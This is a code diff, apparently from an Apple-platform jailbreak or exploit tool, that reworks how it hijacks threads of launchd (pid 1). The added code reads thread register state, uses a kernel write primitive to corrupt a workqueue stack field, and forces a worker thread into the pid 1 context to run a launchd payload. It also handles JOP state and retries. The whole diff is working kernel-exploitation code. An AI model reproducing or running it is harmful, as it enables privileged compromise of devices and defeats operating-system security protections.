-            if (pthread_create(&wt, NULL, TerminusRCWakeThreadMain, NULL) == 0) {
-                pthread_detach(wt);
-                TerminusProgress(@"APP rc launchd wake thread started");
-            } else {
-                TerminusProgress(@"APP rc launchd wake thread failed");
-            }
-        }, 4000, &why);
-        if (!began) {
+        uint64_t threads[8] = {0};
+        int n = TerminusRCTaskThreads(launchdTask, threads, 8);
+        int candIdx[8];
+        int nCand = 0;
+        uint64_t cTro[8] = {0}, cAddr[8] = {0}, cField[8] = {0}, cStack[8] = {0};
+        TerminusSavedState64 cState[8];
+        for (int i = 0; i < n; i++) {
+            uint64_t t = threads[i];
+            uint64_t tro = t ? TerminusRCTroOf(t) : 0;
+            uint64_t ssAddr = 0;
+            TerminusSavedState64 ss;
+            memset(&ss, 0, sizeof(ss));
+            NSString *why = nil;
+            BOOL ssOK = t ? TerminusRCSavedStateRead(t, &ssAddr, &ss, &why) : NO;
+            uint64_t field = 0, stack = 0;
+            BOOL wq = (t && tro && ssOK) ? TerminusRCWorkqProbe(t, &ss, &field, &stack) : NO;
             TerminusProgress([NSString stringWithFormat:
-                @"APP rc launchd attempt=%d begin failed: %@", a, why]);
-            TerminusRCRestoreJop(&s);
-            TerminusRCDropSessionPort(&s);
-            __atomic_store_n(&gTerminusRCWakeStop, 1, __ATOMIC_SEQ_CST);
-            continue;
+                @"APP rc lthread n=%d t=0x%llx tro=0x%llx state=%d addr=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx x0=0x%llx x1=0x%llx x2=0x%llx x3=0x%llx x16=0x%llx cpsr=0x%x wq=%d field=0x%llx stack=0x%llx",
+                i, t, tro, ssOK, ssAddr, ss.pc, ss.lr, ss.sp, ss.x[0], ss.x[1], ss.x[2],
+                ss.x[3], ss.x[16], ss.cpsr, wq, field, stack]);
+            if (wq && nCand < 8) {
+                candIdx[nCand] = i;
+                cTro[nCand] = tro;
+                cAddr[nCand] = ssAddr;
+                cField[nCand] = field;
+                cStack[nCand] = stack;
+                cState[nCand] = ss;
+                nCand++;
+            }
         }
-        uint64_t pidSeen = s.pending.state.x[0];
         TerminusProgress([NSString stringWithFormat:
-            @"APP rc launchd attempt=%d entry pid=0x%llx pc=0x%llx", a, pidSeen, s.pending.state.pc]);
-        if (pidSeen != 1) {
+            @"APP rc launchd round=%d threads=%d workq=%d", round, n, nCand]);
+        if (nCand == 0) continue;
+
+        for (int a = 0; a < nCand && attempt < maxAttempts; a++) {
+            int idx = candIdx[a];
+            uint64_t t = threads[idx];
+            uint64_t tro = cTro[a];
+            uint64_t field = cField[a];
+            uint64_t stack = cStack[a];
+            uint64_t ssAddr = cAddr[a];
+            TerminusSavedState64 ss = cState[a];
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc launchd attempt=%d round=%d idx=%d t=0x%llx tro=0x%llx field=0x%llx stack=0x%llx",
+                attempt, round, idx, t, tro, field, stack]);
+
+            gTerminusRCStackField = 0;
+            gTerminusRCStackOrig = 0;
+            gTerminusRCStackRestored = YES;
+
+            TerminusRCWakeArmBlock arm = ^BOOL{
+                if (TerminusRCTroOf(t) != tro) {
+                    TerminusProgress(@"APP rc arm stale tro");
+                    return NO;
+                }
+                if (TerminusRCRead64(t + TRC_THREAD_WAIT_EVENT_OFF) != field) {
+                    TerminusProgress(@"APP rc arm stale wait event");
+                    return NO;
+                }
+                if (TerminusRCRead64(field) != stack) {
+                    TerminusProgress(@"APP rc arm stack address changed");
+                    return NO;
+                }
+                TerminusSavedState64 now;
+                memset(&now, 0, sizeof(now));
+                if (!TerminusRCRead(ssAddr, &now, sizeof(now)) || (now.flavor & 0xffff) != 0x15 ||
+                    now.pc != ss.pc || now.sp != ss.sp || now.x[16] != TRC_WORKQ_SYSCALL_CODE) {
+                    TerminusProgress(@"APP rc arm stale saved state");
+                    return NO;
+                }
+                uint64_t bad = TRC_WORKQ_BAD_STACKADDR;
+                int r = krw_kwritebuf(field, &bad, 8);
+                uint64_t back = TerminusRCRead64(field);
+                BOOL ok = (r == 0) && (back == bad);
+                TerminusProgress([NSString stringWithFormat:
+                    @"APP rc arm stack write r=%d back=0x%llx ok=%d", r, back, ok]);
+                if (!ok) return NO;
+                gTerminusRCStackField = field;
+                gTerminusRCStackOrig = stack;
+                gTerminusRCStackRestored = NO;
+                return YES;
+            };
+            TerminusRCWakeBlock disarm = ^{
+                if (!gTerminusRCStackField) return;
+                uint64_t back = 0;
+                BOOL ok = TerminusRCWrite64Check(gTerminusRCStackField, gTerminusRCStackOrig, &back);
+                TerminusProgress([NSString stringWithFormat:
+                    @"APP rc disarm stack restore back=0x%llx ok=%d", back, ok]);
+                if (ok) gTerminusRCStackRestored = YES;
+            };
+            TerminusRCWakeBlock wake = ^{
+                TerminusRCStartWakeThreads();
+            };
+
+            TerminusRCSession s;
+            memset(&s, 0, sizeof(s));
+            NSString *why = nil;
+            BOOL began = TerminusRCSessionBeginEx(&s, t, tro, launchdTask, getpidFn,
+                ssAddr, &ss, YES, arm, disarm, wake, 2000, &why);
+            if (!began) {
+                TerminusProgress([NSString stringWithFormat:
+                    @"APP rc launchd attempt=%d begin failed: %@", attempt, why ?: @""]);
+                if (!gTerminusRCStackRestored) disarm();
+                __atomic_store_n(&gTerminusRCWakeStop, 1, __ATOMIC_SEQ_CST);
+                TerminusRCRestoreJop(&s);
+                TerminusRCDropSessionPort(&s);
+                lastWhy = why;
+                attempt++;
+                usleep(150000);
+                continue;
+            }
+
+            uint64_t pidSeen = s.pending.state.x[0];
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc launchd attempt=%d entry pid=0x%llx pc=0x%llx",
+                attempt, pidSeen, s.pending.state.pc]);
+            BOOL ok = NO;
+            if (pidSeen == 1) {
+                TerminusProgress(@"APP rc launchd entered pid=1 context");
+                ok = TerminusRCLaunchdPayload(&s, detail);
+            } else {
+                if (detail) *detail = [NSString stringWithFormat:@"entry pid mismatch 0x%llx idx=%d", pidSeen, idx];
+            }
+            __atomic_store_n(&gTerminusRCWakeStop, 1, __ATOMIC_SEQ_CST);
+            disarm();
             TerminusRCSessionStop(&s);
+            // The worker re-enters workq_kernreturn; if it returns an error
+            // instead of parking it faults at 0x401.  Send it back once or twice.
+            if (s.resumeCustom) {
+                int retries = 0;
+                TerminusExceptionMessage retExc;
+                while (TerminusRCWaitException(s.exPort, &retExc, 500)) {
+                    TerminusProgress([NSString stringWithFormat:
+                        @"APP rc launchd worker returned exc=%u pc=0x%llx x0=0x%llx retry=%d",
+                        retExc.exception, retExc.state.pc, retExc.state.x[0], retries]);
+                    if ((retExc.state.pc & 0xFFFFFFFFFFULL) != TRC_FAKE_LR || retries >= 2) {
+                        TerminusProgress(@"APP rc launchd worker left faulting (no reply)");
+                        break;
+                    }
+                    TerminusThreadState again = s.resumeState;
+                    if (!TerminusRCClearInMachException(s.thread)) break;
+                    TerminusRCReplyRaw(&retExc, &again);
+                    retries++;
+                }
+            }
             TerminusRCRestoreJop(&s);
             TerminusRCDropSessionPort(&s);
-            __atomic_store_n(&gTerminusRCWakeStop, 1, __ATOMIC_SEQ_CST);
-            *detail = [NSString stringWithFormat:@"entry pid mismatch 0x%llx on thread %d", pidSeen, idx];
+            usleep(150000);
+            TerminusProgress([NSString stringWithFormat:@"APP rc launchd payload %@", ok ? @"PASS" : @"FAIL"]);
+            if (ok) return YES;
+            lastWhy = *detail;
+            attempt++;
             continue;
         }
-        TerminusProgress(@"APP rc launchd entered pid=1 context");
-        BOOL ok = TerminusRCLaunchdPayload(&s, detail);
-        TerminusRCSessionStop(&s);
-        TerminusRCRestoreJop(&s);
-        TerminusRCDropSessionPort(&s);
-        __atomic_store_n(&gTerminusRCWakeStop, 1, __ATOMIC_SEQ_CST);
-        usleep(200000);
-        TerminusProgress([NSString stringWithFormat:@"APP rc launchd payload %@", ok ? @"PASS" : @"FAIL"]);
-        return ok;
     }
-    if (!*detail || !(*detail).length) *detail = @"no launchd thread accepted the entry";
+    if (lastWhy.length && (!*detail || !(*detail).length)) *detail = lastWhy;
+    if (!*detail || !(*detail).length) *detail = @"no launchd workqueue thread accepted the entry";
     return NO;
 }
 
